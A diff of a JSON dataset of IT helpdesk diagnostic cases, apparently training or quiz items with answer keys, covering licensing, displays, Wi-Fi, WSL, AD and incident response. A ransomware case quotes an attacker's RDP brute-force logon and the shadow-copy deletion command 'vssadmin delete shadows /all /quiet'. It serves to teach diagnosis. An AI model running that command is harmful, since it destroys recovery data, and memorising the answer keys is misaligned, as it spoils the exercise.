+   "why": "His Acrobat Pro entitlement came from membership of SG-Legal through a synced product profile. The department move removed him from that group, so Adobe dropped his Pro assignment and Acrobat fell back to Reader. Request Acrobat Pro for him under Operations (or add him to the right profile).",
+   "lesson": "Group-driven licensing follows group membership: a move between departments can silently remove a product. When features vanish after a role change, check how that product's licence is assigned.",
    "topics": [
-    "Hardware",
-    "Display"
+    "Licensing",
+    "Identity"
    ],
-   "set": "aplus"
+   "near": {
+    "office_activation": "He's signed in with the right account. The account itself has no Pro product any more."
+   }
   },
   {
    "id": "hd-0118",
@@ -6691,31 +6704,27 @@
    "set": "aplus"
   },
   {
-   "id": "hd-0125",
-   "dx": "license",
-   "from": "Felix, Operations (moved from Legal)",
-   "subj": "Acrobat only lets me read PDFs now",
-   "body": "Since I moved from Legal to Operations, Acrobat opens PDFs but Edit, Combine Files and Redact all show a little lock or ask me to buy something. Last week I could do all of that.",
+   "id": "ap-0068",
+   "dx": "monitor_input",
+   "from": "Abigail, Accounts",
+   "subj": "Pressed 'All Reset' on my monitor, now it just says HDMI 1",
+   "body": "I was adjusting the brightness in my monitor's menu, got lost and pressed 'All Reset'. Since then it just shows 'HDMI 1' in the corner and then 'No signal'. The PC is still running, I can hear Teams.",
    "c": {
-    "chg": "HR change 01/12: Felix moved from Legal to Operations. AD group membership updated automatically: removed from 'SG-Legal', added to 'SG-Operations'.",
-    "ad": "Adobe Admin Console → Users → Felix: product profiles: none. The 'Acrobat Pro - Legal' profile is synced from the AD group 'SG-Legal'. Operations has no Acrobat Pro profile.",
-    "error": "In Acrobat: Help → About shows 'Acrobat Reader'. Edit PDF: 'Upgrade to edit text and images in PDFs.'",
-    "others": "Colleagues still in Legal use all the Pro tools normally.",
-    "remote": "Signing out and back in to Acrobat with his work account: same result."
+    "visual": "The PC is connected to the monitor's DisplayPort socket. After the reset, the menu shows input HDMI 1 and 'Auto source: Off', the factory default for this model.",
+    "swap": "Known-good DisplayPort cable: still 'HDMI 1 / No signal'.",
+    "devmgr": "Display settings, checked over a Quick Assist session: one external monitor detected, 2560x1440, active.",
+    "post": "PC fans running, Teams notification sounds audible."
    },
    "key": [
-    "chg",
-    "ad"
+    "visual"
    ],
-   "why": "His Acrobat Pro entitlement came from membership of SG-Legal through a synced product profile. The department move removed him from that group, so Adobe dropped his Pro assignment and Acrobat fell back to Reader. Request Acrobat Pro for him under Operations (or add him to the right profile).",
-   "lesson": "Group-driven licensing follows group membership: a move between departments can silently remove a product. When features vanish after a role change, check how that product's licence is assigned.",
+   "why": "The factory reset put the monitor back on its default input (HDMI 1) with automatic source detection off, so it ignores the DisplayPort connection the PC uses.",
+   "lesson": "A monitor factory reset returns the input to the default (often HDMI 1) and may turn off auto-detect. After a reset, select the input the PC actually uses.",
    "topics": [
-    "Licensing",
-    "Identity"
+    "Hardware",
+    "Display"
    ],
-   "near": {
-    "office_activation": "He's signed in with the right account. The account itself has no Pro product any more."
-   }
+   "set": "aplus"
   },
   {
    "id": "hd-0126",
@@ -6962,31 +6971,28 @@
    "set": "aplus"
   },
   {
-   "id": "hd-0131",
-   "dx": "pending_reboot",
-   "from": "Lars, Developer",
-   "subj": "Docker Desktop won't start, WSL complains",
-   "body": "IT switched on the features I asked for on Thursday so I can run Docker Desktop. It still won't start and WSL keeps telling me to enable the virtual machine thing, which IT already did!",
+   "id": "ap-0095",
+   "dx": "wifi_driver",
+   "from": "Paulo, Consultant",
+   "subj": "No wireless at the hotel, colleague's laptop works",
+   "body": "In the hotel my laptop doesn't show any networks. My colleague is online on the same hotel network. Airplane mode is off, I checked.",
    "c": {
-    "error": "wsl --install -d Ubuntu: WslRegisterDistribution failed with error: 0x80370102. Please enable the Virtual Machine Platform Windows feature and ensure virtualization is enabled in the BIOS.",
-    "remote": "dism /online /get-featureinfo /featurename:VirtualMachinePlatform\nFeature Name : VirtualMachinePlatform\nState : Enable Pending\nRestart Required : Possible",
-    "res": "Task Manager → Performance → CPU: Virtualization: Enabled. Up time: 5:22:41:09.",
-    "change": "\"I just lock the laptop at night, I never switch it off. Why would I?\""
+    "change": "\"On the train I followed a tips article to save battery and turned off a few things in the network settings.\"",
+    "ipconfig": "ipconfig /all lists only 'Ethernet adapter Ethernet: Media disconnected' and a Bluetooth adapter. No Wireless LAN section at all.",
+    "devmgr": "Network adapters: 'Intel Wi-Fi 6 AX201' with a down-arrow icon. Status: 'This device is disabled. (Code 22)'.",
+    "visual": "Quick settings: no Wi-Fi tile. Airplane mode off."
    },
    "key": [
-    "remote",
-    "res"
+    "devmgr",
+    "ipconfig"
    ],
-   "why": "The Virtual Machine Platform feature was turned on, but Windows optional features only become active after a restart; DISM shows it as 'Enable Pending'. Virtualization is enabled in firmware, so the BIOS hint in the error is a red herring. Restart and WSL 2 and Docker start.",
-   "lesson": "'Enable Pending' (or 'Disable Pending') from DISM means the change isn't live yet. After enabling Windows features, restart before troubleshooting.",
+   "why": "The Wi-Fi adapter was disabled in Windows while following battery tips. A disabled adapter disappears from ipconfig and quick settings. Enable it again.",
+   "lesson": "Wi-Fi missing from quick settings and ipconfig = adapter disabled or missing. Check Device Manager (down arrow, Code 22) and Network Connections, then Enable.",
    "topics": [
-    "Windows",
-    "WSL",
-    "Developers"
+    "Networking",
+    "Laptops"
    ],
-   "near": {
-    "driver": "No driver involved: the feature itself is waiting for something."
-   }
+   "set": "aplus"
   },
   {
    "id": "ap-0076",
@@ -7145,27 +7151,57 @@
    }
   },
   {
-   "id": "ap-0078",
-   "dx": "fuser",
-   "from": "Accounts department",
-   "subj": "Pages scrunch up right at the end of printing",
-   "body": "Our laser prints most of the page, then the sheet crumples up like an accordion just where it should come out of the top. Then it says there's a jam at the back. Changing trays makes no difference.",
+   "id": "hd-0246",
+   "dx": "ransomware",
+   "subj": "Accounts software says the company file is damaged",
+   "body": "Our accounts package won't open the company file this morning, says it's damaged or not a valid file. Our bookkeeper connects to the office server from outside. All the other files on the server look weird too.",
    "c": {
-    "visual": "Jammed sheets are crumpled at the fuser exit, not at the tray. The fuser's exit rollers are worn smooth and one fuser drive gear has a chipped tooth.",
-    "symptom": "Panel: 'Jam in rear door area. Open rear door and remove all paper.' Users hear a grinding noise from the back just before each jam.",
-    "swap": "Freshly opened, dry paper from a different supplier: same jam in the same place.",
-    "others": "\"Every tray, every user.\""
+    "logs": {
+     "table": {
+      "columns": [
+       "Time",
+       "Event",
+       "Detail"
+      ],
+      "rows": [
+       [
+        "Sat 23:02-Sun 02:40",
+        "4625 x 18,430",
+        "An account failed to log on. Logon Type 10. Source 203.0.113.55. Accounts: administrator, admin, scanner, user1..."
+       ],
+       [
+        "Sun 02:41",
+        "4624",
+        "An account was successfully logged on. Logon Type 10. Account: administrator. Source 203.0.113.55"
+       ],
+       [
+        "Sun 02:55",
+        "4688",
+        "New process: vssadmin.exe delete shadows /all /quiet"
+       ]
+      ]
+     },
+     "note": "SRV01 Security log."
+    },
+    "remote": "D:\\Accounts\\Company.qbw renamed Company.qbw.hdx. Every folder contains !!READ_ME!!.txt. Desktop wallpaper changed.",
+    "chg": "Router config: port forward TCP 3389 -> SRV01 added by a support vendor last year 'for the bookkeeper'.",
+    "res": "SRV01 disks healthy, 60% used."
    },
    "key": [
-    "visual",
-    "symptom"
+    "logs",
+    "remote"
    ],
-   "why": "The worn fuser assembly (smooth exit rollers, chipped drive gear) no longer pulls the sheet through at the right speed, so the paper backs up and folds at the fuser exit.",
-   "lesson": "Find where the jam happens. Jams at the tray point to pickup/separation parts; jams at the fuser or exit point to the fuser assembly. Grinding just before a jam often means a damaged drive gear.",
+   "why": "RDP was exposed directly to the internet. An attacker guessed the administrator password overnight, deleted shadow copies and ran ransomware on the server. Disconnect it, remove the port forward, reset credentials, restore from offline backup, and give the bookkeeper a VPN.",
+   "lesson": "RDP open to the internet gets brute-forced. Thousands of 4625 type 10 logons followed by a 4624 means someone got in. Shadow copy deletion is a classic step before encryption.",
    "topics": [
-    "Printers"
+    "Security",
+    "RDP",
+    "Incident response"
    ],
-   "set": "aplus"
+   "near": {
+    "phish": "Nobody clicked anything: look at how the attacker logged on to the server."
+   },
+   "from": "Karen, Office Manager (small office)"
   },
   {
    "id": "hd-0136",
@@ -7453,30 +7489,30 @@
    "set": "aplus"
   },
   {
-   "id": "hd-0143",
-   "dx": "driver",
-   "from": "Sophie, Training team",
-   "subj": "Laptop speakers dead, 'No output devices found'",
-   "body": "My laptop has no sound at all since Wednesday. The little speaker icon has a red cross and says no output devices found. My USB headset works, but I need the speakers for training sessions.",
+   "id": "hd-0144",
+   "dx": "computer_disabled",
+   "from": "Tutor, Training Lab",
+   "subj": "Lab PC 7 won't log anyone in",
+   "body": "Training lab PC 7 shows the trust relationship error for every trainee who tries it. The other 15 lab PCs are fine. It was taken away by security last week and came back on Friday.",
    "c": {
-    "remote": "Device Manager → Sound, video and game controllers → Realtek(R) Audio (yellow triangle): 'This device is not working properly because Windows cannot load the drivers required for this device. (Code 31)'. Driver installed 11/26/2026; 'Roll Back Driver' available.",
-    "chg": "Intune driver update policy: 'Realtek - Audio' approved for the EliteBook fleet on Tuesday evening.",
-    "others": "Twelve other people with the same laptop model have raised 'no sound' tickets since Wednesday morning.",
-    "change": "\"I didn't install anything. It said it was updating when I shut it down on Tuesday.\"",
-    "res": "CPU, RAM and disk normal. Windows Audio service running."
+    "ad": "Get-ADComputer LAB-PC-07 -Properties Enabled,Description,whenChanged\nEnabled     : False\nDescription : Disabled by SOC - INC-5521 - EDR alert\nwhenChanged : 26/11/2026 15:02:41",
+    "chg": "INC-5521: EDR alert on LAB-PC-07 investigated, closed as false positive on 04/12. Actions: network isolation lifted in the EDR console; device returned to the lab. AD account: no action recorded.",
+    "logs": "gpupdate /force (as local admin): Computer policy could not be updated successfully. The following errors were encountered: The processing of Group Policy failed. Windows could not authenticate to the Active Directory service on a domain controller.",
+    "ping": "LAB-PC-07 reaches DC01 and DC02; DNS resolves the domain normally.",
+    "others": "All other lab PCs log trainees in normally."
    },
    "key": [
-    "remote",
+    "ad",
     "chg"
    ],
-   "why": "Tuesday's approved audio driver can't load on this model (Code 31), so Windows has no working speaker device. The USB headset uses its own generic USB audio driver, which is why it still works. Roll back the Realtek driver and revoke that approval for the fleet.",
-   "lesson": "A built-in device dies across one hardware model on the same day: check Device Manager codes and what driver was approved or pushed. A working USB equivalent points at the built-in device's driver, not the OS sound stack.",
+   "why": "During the incident the SOC disabled the PC's computer account as part of containment. When the alert was closed they lifted the EDR network isolation but never re-enabled the AD object, so the PC can't authenticate to the domain. Re-enable it and add the step to the incident closure checklist.",
+   "lesson": "Containment actions must be reversed one by one when an incident closes. A disabled computer account is a common leftover: check the object's Enabled flag and description.",
    "topics": [
-    "Drivers",
-    "Intune"
+    "Active Directory",
+    "Incident response"
    ],
    "near": {
-    "hdd_update_stuck": "The update installed. It's the driver it installed that doesn't load."
+    "dc_unreachable": "The PC reaches the DCs fine; they refuse to authenticate it."
    }
   },
   {
@@ -7507,30 +7543,30 @@
    "set": "aplus"
   },
   {
-   "id": "hd-0144",
-   "dx": "computer_disabled",
-   "from": "Tutor, Training Lab",
-   "subj": "Lab PC 7 won't log anyone in",
-   "body": "Training lab PC 7 shows the trust relationship error for every trainee who tries it. The other 15 lab PCs are fine. It was taken away by security last week and came back on Friday.",
+   "id": "hd-0143",
+   "dx": "driver",
+   "from": "Sophie, Training team",
+   "subj": "Laptop speakers dead, 'No output devices found'",
+   "body": "My laptop has no sound at all since Wednesday. The little speaker icon has a red cross and says no output devices found. My USB headset works, but I need the speakers for training sessions.",
    "c": {
-    "ad": "Get-ADComputer LAB-PC-07 -Properties Enabled,Description,whenChanged\nEnabled     : False\nDescription : Disabled by SOC - INC-5521 - EDR alert\nwhenChanged : 26/11/2026 15:02:41",
-    "chg": "INC-5521: EDR alert on LAB-PC-07 investigated, closed as false positive on 04/12. Actions: network isolation lifted in the EDR console; device returned to the lab. AD account: no action recorded.",
-    "logs": "gpupdate /force (as local admin): Computer policy could not be updated successfully. The following errors were encountered: The processing of Group Policy failed. Windows could not authenticate to the Active Directory service on a domain controller.",
-    "ping": "LAB-PC-07 reaches DC01 and DC02; DNS resolves the domain normally.",
-    "others": "All other lab PCs log trainees in normally."
+    "remote": "Device Manager → Sound, video and game controllers → Realtek(R) Audio (yellow triangle): 'This device is not working properly because Windows cannot load the drivers required for this device. (Code 31)'. Driver installed 11/26/2026; 'Roll Back Driver' available.",
+    "chg": "Intune driver update policy: 'Realtek - Audio' approved for the EliteBook fleet on Tuesday evening.",
+    "others": "Twelve other people with the same laptop model have raised 'no sound' tickets since Wednesday morning.",
+    "change": "\"I didn't install anything. It said it was updating when I shut it down on Tuesday.\"",
+    "res": "CPU, RAM and disk normal. Windows Audio service running."
    },
    "key": [
-    "ad",
+    "remote",
     "chg"
    ],
-   "why": "During the incident the SOC disabled the PC's computer account as part of containment. When the alert was closed they lifted the EDR network isolation but never re-enabled the AD object, so the PC can't authenticate to the domain. Re-enable it and add the step to the incident closure checklist.",
-   "lesson": "Containment actions must be reversed one by one when an incident closes. A disabled computer account is a common leftover: check the object's Enabled flag and description.",
+   "why": "Tuesday's approved audio driver can't load on this model (Code 31), so Windows has no working speaker device. The USB headset uses its own generic USB audio driver, which is why it still works. Roll back the Realtek driver and revoke that approval for the fleet.",
+   "lesson": "A built-in device dies across one hardware model on the same day: check Device Manager codes and what driver was approved or pushed. A working USB equivalent points at the built-in device's driver, not the OS sound stack.",
    "topics": [
-    "Active Directory",
-    "Incident response"
+    "Drivers",
+    "Intune"
    ],
    "near": {
-    "dc_unreachable": "The PC reaches the DCs fine; they refuse to authenticate it."
+    "hdd_update_stuck": "The update installed. It's the driver it installed that doesn't load."
    }
   },
   {
@@ -7778,29 +7814,30 @@
    "set": "aplus"
   },
   {
-   "id": "hd-0150",
-   "dx": "dhcp_exhausted",
-   "from": "Events team",
-   "subj": "Half the visitors at partner day can't get online",
-   "body": "We have about 300 partners in the atrium for our annual partner day. The first lot got online fine, but since the coffee break nobody new can, and some who stepped out can't get back on.",
+   "id": "hd-0104",
+   "dx": "pw_expired",
+   "from": "Backup report (automated)",
+   "subj": "Backup summary: 0 of 14 succeeded",
+   "body": "Nightly backup summary for 05/12/2026: 14 failed, 0 succeeded. Error on all: 'Unable to connect to the backup agent service'. Previous night: 14 succeeded.",
    "c": {
-    "svc": "DHCP01 → scope 172.20.60.0/24 'EVENT': 253 addresses, 253 in use (100%), lease 24 hours. Leases are 2-3 per attendee (laptop, phone, tablet).",
-    "logs": "DHCP01 Event 1063: There are no IP addresses available for lease in the scope or superscope \"172.20.60.0\".",
-    "ipcfg": "Visitor's phone: connected to PARTNER-DAY, 'No internet', IP 169.254.212.9.",
-    "chg": "Event network set up from last year's template (120 attendees)."
+    "svc": "BKP01: service 'Backup Agent Service' is Stopped. Log On As: CORP\\svc-backup. Manual start → Error 1069: The service did not start due to a logon failure.",
+    "logs": "BKP01 System log, Event 7000: The Backup Agent Service service failed to start due to the following error: The service did not start due to a logon failure.\nBKP01 Security log, Event 4625: Logon Type 5, Account Name svc-backup, Status 0xC000006E, Sub Status 0xC0000071.",
+    "ad": "Get-ADUser svc-backup -Properties PasswordLastSet,PasswordNeverExpires,PasswordExpired\nPasswordLastSet      : 05/09/2026 02:10:51\nPasswordNeverExpires : False\nPasswordExpired      : True",
+    "res": "BKP01 C: 38% used; backup target NAS 52% free.",
+    "chg": "No changes logged against BKP01 or the backup software."
    },
    "key": [
-    "svc",
-    "logs"
+    "logs",
+    "ad"
    ],
-   "why": "The event scope was sized from last year's template for 120 people. With 300 attendees carrying two or three devices each, all 253 addresses were leased by the coffee break, and with a 24-hour lease none come back. Widen the scope (a /22) and shorten the lease to an hour for event networks.",
-   "lesson": "Size DHCP scopes for devices, not people: assume two or three per person, and use short leases on visitor networks.",
+   "why": "The backup service runs as a normal domain account that follows the 90-day password policy. Its password expired, so the service can't log on (Error 1069, sub status 0xC0000071) and every backup fails. Set a new password and update the service; better, move it to a group managed service account.",
+   "lesson": "Event 7000 or Error 1069 'logon failure' on a service: check the service account's password status first. Service accounts should be gMSAs or have managed rotation, not the user expiry policy.",
    "topics": [
-    "DHCP",
-    "Events"
+    "Active Directory",
+    "Service accounts"
    ],
    "near": {
-    "wifi_guest": "They're on the right network. It has no addresses left to give them."
+    "service_crashed": "The service didn't crash: it can't log on. Why not?"
    }
   },
   {
@@ -7906,30 +7943,30 @@
    "set": "aplus"
   },
   {
-   "id": "hd-0153",
-   "dx": "mailbox_full",
-   "from": "Rosa, Executive Assistant",
-   "subj": "Meetings I book for the CEO don't appear in his calendar",
-   "body": "Meeting invites I send to the CEO haven't shown up in his calendar since yesterday, and I've had some error emails back that I didn't really understand. Invites to the other directors are fine.",
+   "id": "hd-0183",
+   "dx": "vpn_client_cert",
+   "from": "Ravi (external contractor)",
+   "subj": "Remote access stopped working on my anniversary",
+   "body": "I've been contracting for you for exactly one year today and the remote access tool stopped working this morning. It was fine last night. Nothing changed on my side.",
    "c": {
-    "error": "Delivery has failed to these recipients or groups: CEO. Diagnostic: Remote Server returned '554 5.2.2 mailbox full; STOREDRV.Deliver.Exception:QuotaExceededException.MapiExceptionShutoffQuotaExceeded'",
-    "res": "Exchange 2019 (on-premises): Get-MailboxStatistics ceo | fl TotalItemSize → 10 GB (10,737,385,112 bytes)",
-    "ad": "Get-Mailbox ceo | fl UseDatabaseQuotaDefaults,Database → True, DB03.\nGet-MailboxDatabase DB03 | fl ProhibitSendReceiveQuota → 10 GB",
-    "chg": "Last week the CEO's mailbox was moved from DB01 (no quota, executive database) to DB03 during a storage clean-up.",
-    "others": "Other directors' mailboxes on DB01 receive invites normally."
+    "error": "\"The OpenVPN log on my laptop says 'TLS Error: TLS handshake failed' and then it retries forever.\"",
+    "logs": "vpn01 /var/log/openvpn.log:\n203.0.113.88:51522 VERIFY ERROR: depth=0, error=certificate has expired: CN=contractor-ravi\n203.0.113.88:51522 TLS Error: TLS handshake failed",
+    "svc": "openssl x509 -in contractor-ravi.crt -noout -enddate\nnotAfter=Dec  6 07:12:44 2026 GMT\n(contractor certificates are issued for 365 days)",
+    "clock": "Ravi's laptop and vpn01 both on correct time.",
+    "ad": "Contract end date in HR: 31 Mar 2027. Account active."
    },
    "key": [
-    "error",
-    "ad"
+    "logs",
+    "svc"
    ],
-   "why": "When the CEO's mailbox moved to DB03 it picked up that database's default 10 GB send/receive limit, and his mailbox is right at it, so Exchange refuses new items, including meeting requests. Give the mailbox its own quota (or move it back) and review what else changed in the move.",
-   "lesson": "Mailbox quotas can come from the database defaults. After a mailbox move, check UseDatabaseQuotaDefaults and the target database's limits.",
+   "why": "Each contractor's VPN profile contains a personal certificate valid for 365 days. Ravi's expired this morning, so the VPN server refuses the TLS handshake. Issue a new certificate and profile, and track expiry dates against contract end dates.",
+   "lesson": "'TLS handshake failed' on the user's side is vague; the server's log says why. Certificates issued for a year expire on the anniversary, so track them.",
    "topics": [
-    "Exchange Server",
-    "Email"
+    "VPN",
+    "PKI"
    ],
    "near": {
-    "mail_rule": "No rule is involved: the NDR gives a clear 5.2.2 status code."
+    "cert_expired": "Close, but the server's certificate is fine. The log names whose certificate expired."
    }
   },
   {
@@ -8119,31 +8156,29 @@
    "set": "aplus"
   },
   {
-   "id": "hd-0158",
-   "dx": "printer_ip",
-   "from": "Sasha, Design",
-   "subj": "Only the Mac users can't print to the third-floor printer",
-   "body": "Since we came back to the third floor after the refurbishment, none of the Mac users in Design can print to the colour printer. The Windows people in the same team print to it fine.",
+   "id": "hd-0196",
+   "dx": "file_locked",
+   "from": "Nils, Projects",
+   "subj": "Can't rename the finished project folder",
+   "body": "The project ended so I'm renaming P:\\Projects\\Harbour to Harbour_CLOSED like the procedure says. Windows says it can't, because something is open. I've closed everything on my PC!",
    "c": {
-    "remote": "Mac: System Settings → Printers → FL3-COLOUR: added as 'IP' printer, address 10.40.3.25. Windows queue \\\\print01\\FL3-COLOUR: port uses the name prn-fl3-colour.corp.example.",
-    "dns": "prn-fl3-colour.corp.example → 10.40.3.68 (dynamic DNS record, updated 23/11/2026).",
-    "svc": "DHCP01: printer's MAC leased 10.40.3.68 since 23/11/2026. No reservation; it was switched off for three weeks during the refurbishment and its old lease expired.",
-    "ping": "From a Mac: 10.40.3.25 → Request timeout. 10.40.3.68 → replies.",
-    "others": "All Windows users print fine. All Macs fail."
+    "error": "\"'Folder In Use. The action can't be completed because the folder or a file in it is open in another program. Close the folder or file and try again.'\"",
+    "svc": "FILES01 Open Files, filtered on 'Harbour': \\Projects\\Harbour\\Drawings\\quay-section-B.pdf, Accessed By e.ortega, Open Mode Read. Nothing open by nlund.",
+    "ad": "nlund has Modify on P:\\Projects and renamed two other project folders this month.",
+    "others": "\"Elena in Site Ops still looks at the Harbour drawings sometimes.\""
    },
    "key": [
-    "remote",
-    "svc"
+    "svc",
+    "error"
    ],
-   "why": "The printer was off long enough for its DHCP lease to expire and came back with a new address. The Windows queue uses the printer's DNS name, which was updated automatically, so Windows users never noticed. The Macs were added by raw IP and still point at the old one. Re-add them by name (or via the print server) and give the printer a reservation.",
-   "lesson": "If one group of users fails and another doesn't, compare how each connects. Printers added by IP break when the IP changes; names and reservations survive.",
+   "why": "Elena has a PDF from the project open on her PC. An open handle on any file inside a folder stops the folder being renamed on the server, even though nothing is open on Nils's PC. Ask her to close it (or close the handle on the server), then rename.",
+   "lesson": "'Open in another program' on a network folder can mean another person's program. The file server's Open Files list shows who.",
    "topics": [
-    "Printing",
-    "macOS",
-    "DHCP"
+    "Windows Server",
+    "File shares"
    ],
    "near": {
-    "printer_driver": "Nothing is even reaching the printer from the Macs. Check where they're sending it."
+    "group_missing": "He has Modify and renamed other folders fine. Something is holding a file open."
    }
   },
   {
@@ -8393,28 +8428,31 @@
    }
   },
   {
-   "id": "ap-0095",
-   "dx": "wifi_driver",
-   "from": "Paulo, Consultant",
-   "subj": "No wireless at the hotel, colleague's laptop works",
-   "body": "In the hotel my laptop doesn't show any networks. My colleague is online on the same hotel network. Airplane mode is off, I checked.",
+   "id": "hd-0131",
+   "dx": "pending_reboot",
+   "from": "Lars, Developer",
+   "subj": "Docker Desktop won't start, WSL complains",
+   "body": "IT switched on the features I asked for on Thursday so I can run Docker Desktop. It still won't start and WSL keeps telling me to enable the virtual machine thing, which IT already did!",
    "c": {
-    "change": "\"On the train I followed a tips article to save battery and turned off a few things in the network settings.\"",
-    "ipconfig": "ipconfig /all lists only 'Ethernet adapter Ethernet: Media disconnected' and a Bluetooth adapter. No Wireless LAN section at all.",
-    "devmgr": "Network adapters: 'Intel Wi-Fi 6 AX201' with a down-arrow icon. Status: 'This device is disabled. (Code 22)'.",
-    "visual": "Quick settings: no Wi-Fi tile. Airplane mode off."
+    "error": "wsl --install -d Ubuntu: WslRegisterDistribution failed with error: 0x80370102. Please enable the Virtual Machine Platform Windows feature and ensure virtualization is enabled in the BIOS.",
+    "remote": "dism /online /get-featureinfo /featurename:VirtualMachinePlatform\nFeature Name : VirtualMachinePlatform\nState : Enable Pending\nRestart Required : Possible",
+    "res": "Task Manager → Performance → CPU: Virtualization: Enabled. Up time: 5:22:41:09.",
+    "change": "\"I just lock the laptop at night, I never switch it off. Why would I?\""
    },
    "key": [
-    "devmgr",
-    "ipconfig"
+    "remote",
+    "res"
    ],
-   "why": "The Wi-Fi adapter was disabled in Windows while following battery tips. A disabled adapter disappears from ipconfig and quick settings. Enable it again.",
-   "lesson": "Wi-Fi missing from quick settings and ipconfig = adapter disabled or missing. Check Device Manager (down arrow, Code 22) and Network Connections, then Enable.",
+   "why": "The Virtual Machine Platform feature was turned on, but Windows optional features only become active after a restart; DISM shows it as 'Enable Pending'. Virtualization is enabled in firmware, so the BIOS hint in the error is a red herring. Restart and WSL 2 and Docker start.",
+   "lesson": "'Enable Pending' (or 'Disable Pending') from DISM means the change isn't live yet. After enabling Windows features, restart before troubleshooting.",
    "topics": [
-    "Networking",
-    "Laptops"
+    "Windows",
+    "WSL",
+    "Developers"
    ],
-   "set": "aplus"
+   "near": {
+    "driver": "No driver involved: the feature itself is waiting for something."
+   }
   },
   {
    "id": "hd-0165",
@@ -8625,31 +8663,32 @@
    "set": "aplus"
   },
   {
-   "id": "hd-0169",
-   "dx": "display_cable",
-   "from": "Facilities, Boardroom bookings",
-   "subj": "Boardroom TV keeps blacking out during presentations",
-   "body": "When people plug into the boardroom table connector, the big TV shows their laptop, then goes black for a few seconds every minute or so, sometimes with little white sparkles. Very embarrassing in front of the board.",
+   "id": "hd-0286",
+   "dx": "outlook_addin",
+   "subj": "Outlook keeps saying it had a serious problem and closing",
+   "body": "Since Monday most of the finance team's Outlook shows a message about a 'serious problem' and closes, sometimes several times a day. When it reopens it's fine for a while. Other departments seem OK.",
    "c": {
-    "others": "\"Every laptop does it, Macs and Windows ones.\"",
-    "remote": "Laptop display settings: 3840x2160 at 60 Hz to the TV. Changed to 1920x1080 at 60 Hz: picture rock solid for 30 minutes.",
-    "chg": "AV project closed 3 weeks ago: 'Replace 1080p projector with 85-inch 4K TV. Re-use the existing 15 m HDMI run under the floor (labelled High Speed, installed 2014).'",
-    "svc": "The TV's built-in media player plays a 4K test video from USB perfectly."
+    "error": "\"Outlook experienced a serious problem with the 'ExampleInvoice Capture' add-in. If you have seen this message multiple times, you should disable this add-in and check to see if an update is available.\"",
+    "logs": "Application Error 1000: Faulting application name: OUTLOOK.EXE, Faulting module name: InvCapture64.dll, Exception code: 0xc0000005.",
+    "chg": "CHG-4420 (Mon): Invoice capture add-in v5 deployed to Finance.",
+    "remote": "With the add-in disabled for one user for two days: no crashes.",
+    "res": "OST sizes normal. Office build current."
    },
    "key": [
-    "remote",
-    "chg"
+    "error",
+    "logs",
+    "remote"
    ],
-   "why": "4K at 60 Hz needs about 18 Gbit/s, but the old under-floor lead was only certified for 10.2 Gbit/s, and over 15 m it can't carry the signal cleanly. Bit errors show up as sparkles and the TV drops the link. At 1080p it copes. Replace it with a Premium/Ultra High Speed certified lead (or an active/fibre HDMI cable for that length).",
-   "lesson": "Sparkles and periodic blackouts that disappear at a lower resolution mean the cable can't carry the bandwidth. Check the cable's certification whenever the display is upgraded.",
+   "why": "The invoice capture add-in deployed on Monday crashes inside Outlook. Outlook names it in the warning and the crash event names its DLL, and disabling it stops the crashes. Roll it back for Finance until the vendor fixes it.",
+   "lesson": "When Outlook names an add-in in its crash warning, believe it. Check what was deployed to that department just before it started.",
    "topics": [
-    "Hardware",
-    "AV",
-    "Displays"
+    "Outlook",
+    "Microsoft 365"
    ],
    "near": {
-    "gpu_failing": "Every laptop does it, Mac and Windows alike. Look at what they all share on the way to the TV."
-   }
+    "ost_corrupt": "A cache problem wouldn't hit a whole team at once after a deployment. What does the warning name?"
+   },
+   "from": "Finance team (via team lead)"
   },
   {
    "id": "ap-0098",
@@ -8704,30 +8743,27 @@
    }
   },
   {
-   "id": "hd-0171",
-   "dx": "cryptominer",
-   "from": "Building manager",
-   "subj": "Workstation in design studio roaring all night",
-   "body": "Security say one of the big computers in the design studio is howling every night with the fans at full blast, and the room is warm in the morning. In the daytime it's quiet. It's Ezra's, and he leaves at 5.",
+   "id": "ap-0063",
+   "dx": "wifi_interference",
+   "from": "Callum, freelance accountant",
+   "subj": "Garden office laptop crawls, house is fine",
+   "body": "I moved my desk into the new garden office at the bottom of the garden. Out there web pages take forever and uploads to my clients' portals time out. Back in the kitchen everything is quick.",
    "c": {
-    "res": "Remote check at 23:40: GPU 99% utilisation, 81 C. CPU 12%. Busy process: 'nvcontainer-helper.exe' in C:\\Users\\Public\\Libraries\\ (not a driver location). At 11:00 the next day the process isn't running.",
-    "logs": "Task Scheduler: task 'GPU Driver Telemetry' starts the helper at 19:00 and kills it at 07:00, created 14 Nov under ezra.k. Firewall log: outbound TCP 4444 to 198.51.100.200 from that process all night.",
-    "change": "\"Mid-November I installed a free 'render accelerator' plug-in I found on a forum.\"",
-    "svc": "Render farm queue: no jobs submitted from Ezra's workstation outside office hours."
+    "ipconfig": "In the garden office: Signal 30%, Rssi -79, Band 2.4 GHz, Receive rate 26 Mbps. In the kitchen: Signal 95%, Band 5 GHz, Receive rate 866.7 Mbps.",
+    "visual": "The garden office is about 25 m from the house and has a metal-clad wall facing it. The only router is in the hallway at the front of the house.",
+    "taskmgr": "No unusual CPU, memory or disk load.",
+    "change": "\"Same laptop as always. I just moved desks.\""
    },
    "key": [
-    "res",
-    "logs"
+    "ipconfig",
+    "visual"
    ],
-   "why": "The 'render accelerator' installed a GPU miner that a scheduled task runs only at night, when nobody notices the noise. It sits outside any driver folder and talks to an external pool all night, and there are no legitimate render jobs. Isolate the machine, remove it, reset credentials and block the plug-in source.",
-   "lesson": "A GPU working hard when nobody is and no jobs are queued: find the process, its path and how it starts. Miners hide in schedules and fake driver names.",
+   "why": "Distance and the metal cladding leave the garden office with a very weak signal, so the laptop drops to 2.4 GHz at a low data rate with retries.",
+   "lesson": "Speed that depends on where you sit = signal strength. Fix coverage (mesh node, outdoor point-to-point link, or a cable to an access point in the outbuilding) rather than the laptop.",
    "topics": [
-    "Security",
-    "Windows"
+    "Networking"
    ],
-   "near": {
-    "hdc_av_scan": "An antivirus scan doesn't use the GPU, live in a public folder or talk to port 4444 all night."
-   }
+   "set": "aplus"
   },
   {
    "id": "ap-0099",
@@ -8889,26 +8925,27 @@
    }
   },
   {
-   "id": "ap-0101",
-   "dx": "touch_calibration",
-   "from": "Visitor centre, Wayfinding kiosk",
-   "subj": "Kiosk taps land in the wrong place after the remount",
-   "body": "We remounted the wayfinding kiosk screen from landscape to portrait. The picture rotated fine in Windows, but tapping the map selects things in a completely different spot.",
+   "id": "ap-0139",
+   "dx": "display_cable",
+   "from": "Ola, Graphic designer",
+   "subj": "New 4K screen sparkles and blacks out",
